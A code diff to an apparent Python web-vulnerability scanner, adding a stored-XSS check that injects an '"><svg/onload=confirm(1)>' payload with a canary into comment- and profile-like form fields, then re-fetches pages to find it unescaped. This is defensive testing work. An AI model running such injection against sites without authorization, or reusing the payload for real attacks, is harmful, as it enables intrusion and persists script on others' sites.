@@ -2011,6 +2011,58 @@ async def _establish_login(client: "HttpClient", login: dict) -> bool:
     return ok
 
 
+# ── second-order / stored XSS ────────────────────────────────────────────────
+_STORE_SINK = re.compile(
+    r"name|comment|message|body|content|text|title|subject|desc|bio|note|review|feedback|"
+    r"author|nick|display|about|signature|status|post|reply|remark", re.I)
+
+
+async def _detect_stored_xss(client, sm: "SiteMap", points: list,
+                             max_inject: int = 8, max_pages: int = 15) -> list:
+    """Second-order / stored XSS: inject a unique canary (with an executable break-out) into plausible
+    stored-data sinks (form/body/query fields), then RE-FETCH the crawled pages and flag any canary
+    that comes back UNESCAPED on a LATER request/page — i.e. persisted, not just echoed immediately.
+    Non-destructive marker (svg/onload=confirm). Bounded + best-effort."""
+    seeds = [p for p in points
+             if p.kind in ("body", "query") and _STORE_SINK.search(p.name or "")][:max_inject]
+    if not seeds:
+        return []
+    injected = {}                                  # canary -> InsertionPoint
+    for p in seeds:
+        canary = "zqsto" + format(abs(hash((p.name, p.base.url))) & 0xFFFFFF, "06x")
+        marker = f'"><svg/onload=confirm(1)>{canary}'
+        try:
+            await client.send(p.mutate(marker))
+            injected[canary] = p
+        except Exception:
+            pass
+    if not injected:
+        return []
+    findings, seen = [], set()
+    pages = [r for r in sm.requests if r.method == "GET"][:max_pages]
+    for r in pages:
+        try:
+            resp = await client.send(Request(method="GET", url=r.url, headers=dict(r.headers)))
+        except Exception:
+            continue
+        body = resp.text or ""
+        for canary, p in injected.items():
+            if canary not in body:
+                continue
+            # executable context? the raw '<svg/onload' survived (NOT HTML-escaped to &lt;svg)
+            raw_ok = "<svg/onload=confirm(1)>" + canary in body or ("<svg/onload=" in body and canary in body)
+            escaped = ("&lt;svg" in body) or ("&#x3c;svg" in body.lower())
+            key = (p.name, _url.urlparse(r.url).path)
+            if raw_ok and not escaped and key not in seen:
+                seen.add(key)
+                findings.append(WebFinding(
+                    "xss", "high", r.url, p.name,
+                    f"STORED / second-order XSS: a canary injected in {p.name!r} at {p.base.url} "
+                    f"was reflected UNESCAPED in an executable context on {r.url} (persisted).",
+                    "stored", 0.9, verified=True))
+    return findings
+
+
 # ── orchestrator (Layer 3) ──────────────────────────────────────────────────
 async def run_web_audit(seed: str, oob=None, proxy: str = "", max_pages: int = 25,
                         max_points: int = 60, time_checks: bool = True,
@@ -2103,6 +2155,14 @@ async def run_web_audit(seed: str, oob=None, proxy: str = "", max_pages: int = 2
         points = list(heavy.values()) + list(light.values())
         aa = ActiveAuditor(client, oob=oob, time_checks=time_checks, max_points=max_points)
         findings += await aa.audit(points)
+        # SECOND-ORDER / STORED XSS: inject a canary into stored-data sinks, then re-fetch pages and
+        # flag any canary that comes back UNESCAPED on a LATER request/page (env-gated + budgeted).
+        try:
+            import os as _osx
+            if _osx.getenv("WEB_AUDIT_STORED_XSS", "true").lower() in ("true", "1", "yes"):
+                findings += await _detect_stored_xss(client, sm, points)
+        except Exception as _sxe:
+            logger.debug(f"[web_audit] stored-xss pass skipped: {_sxe}")
     finally:
         if own_client:
             await client.__aexit__(None, None, None)
